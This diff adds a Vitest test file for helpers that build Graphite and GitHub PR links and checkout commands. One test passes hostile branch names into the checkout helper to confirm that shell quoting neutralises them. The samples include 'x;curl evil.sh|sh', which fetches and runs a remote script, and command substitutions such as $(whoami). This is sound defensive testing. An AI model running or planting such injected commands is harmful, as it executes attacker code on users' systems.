@@ -1,0 +1,99 @@
+import { describe, expect, it } from 'vitest'
+import { checkoutCommand, firstCommentId, prWebUrl, resolveGraphite, threadWebUrl } from './prLinks'
+import type { ConvEvent } from './types'
+
+describe('resolveGraphite', () => {
+  it('follows detection on auto', () => {
+    expect(resolveGraphite('auto', true)).toBe(true)
+    expect(resolveGraphite('auto', false)).toBe(false)
+  })
+
+  it('lets the viewer overrule detection', () => {
+    expect(resolveGraphite('on', false)).toBe(true)
+    expect(resolveGraphite('off', true)).toBe(false)
+  })
+})
+
+describe('prWebUrl', () => {
+  const pr = { repo: 'acme/site', number: 4272, url: 'https://github.com/acme/site/pull/4272' }
+
+  it('leads to the right host', () => {
+    expect(prWebUrl(pr, false)).toBe(pr.url)
+    expect(prWebUrl(pr, true)).toBe('https://app.graphite.com/github/pr/acme/site/4272')
+  })
+})
+
+describe('threadWebUrl', () => {
+  const pr = {
+    repo: 'acme/site',
+    number: 4272,
+    title: 'feat(ui-forms): improve field validation message',
+  }
+  const commentId = 'PRRC_kwDOAcMeSt8AAAABCbXpPA'
+  const github = 'https://github.com/acme/site/pull/4272#discussion_r1'
+
+  it('links a code thread to its comment on Graphite', () => {
+    expect(threadWebUrl({ thread: { kind: 'code', url: github }, pr, commentId, graphite: true })).toBe(
+      'https://app.graphite.com/github/pr/acme/site/4272/feat(ui-forms)-improve-field-validation-message#comment-PRRC_kwDOAcMeSt8AAAABCbXpPA',
+    )
+  })
+
+  it('keeps the thread\'s own link without Graphite', () => {
+    expect(threadWebUrl({ thread: { kind: 'code', url: github }, pr, commentId, graphite: false })).toBe(github)
+  })
+
+  it.each(['main', 'review_summary', 'review_request'] as const)('opens the PR on Graphite for a %s thread', (kind) => {
+    expect(threadWebUrl({ thread: { kind, url: github }, pr, graphite: true }))
+      .toBe('https://app.graphite.com/github/pr/acme/site/4272')
+  })
+
+  it('falls back to the PR for a code thread without a known comment', () => {
+    expect(threadWebUrl({ thread: { kind: 'code', url: github }, pr, graphite: true }))
+      .toBe('https://app.graphite.com/github/pr/acme/site/4272')
+  })
+
+  it('leaves nothing in the slug that could break out of the path', () => {
+    const url = threadWebUrl({
+      thread: { kind: 'code', url: github },
+      pr: { ...pr, title: 'fix: a/b?c=d#e & "f" ' },
+      commentId,
+      graphite: true,
+    })
+    expect(url).toBe(`https://app.graphite.com/github/pr/acme/site/4272/fix-a-b-c-d-e-f#comment-${commentId}`)
+  })
+})
+
+describe('firstCommentId', () => {
+  const event = (id: string, threadKey: string, kind: ConvEvent['kind'] = 'comment') => ({ id, threadKey, kind }) as ConvEvent
+
+  it('finds the thread\'s first comment', () => {
+    const events = [event('other', 'B'), event('push', 'A', 'push'), event('first', 'A'), event('second', 'A')]
+    expect(firstCommentId({ events }, 'A')).toBe('first')
+  })
+
+  it('finds nothing on an empty thread', () => {
+    expect(firstCommentId({ events: [] }, 'A')).toBeUndefined()
+  })
+})
+
+describe('checkoutCommand', () => {
+  const pr = { number: 7, headRef: 'pb/feat-1', isCrossRepository: false }
+
+  it('uses the tool the repo uses', () => {
+    expect(checkoutCommand(pr, false)).toBe('gh pr checkout 7')
+    expect(checkoutCommand(pr, true)).toBe('gt get pb/feat-1')
+  })
+
+  it('uses gh for a fork, whose branch isn\'t on origin', () => {
+    expect(checkoutCommand({ ...pr, isCrossRepository: true }, true)).toBe('gh pr checkout 7')
+  })
+
+  it.each([
+    ['x;curl evil.sh|sh', `gt get 'x;curl evil.sh|sh'`],
+    ['$(whoami)', `gt get '$(whoami)'`],
+    ['`whoami`', `gt get '\`whoami\`'`],
+    [`it's`, `gt get 'it'\\''s'`],
+  ])('quotes a branch named %s so pasting it can\'t run anything', (headRef, expected) => {
+    expect(checkoutCommand({ ...pr, headRef }, true)).toBe(expected)
+  })
+})
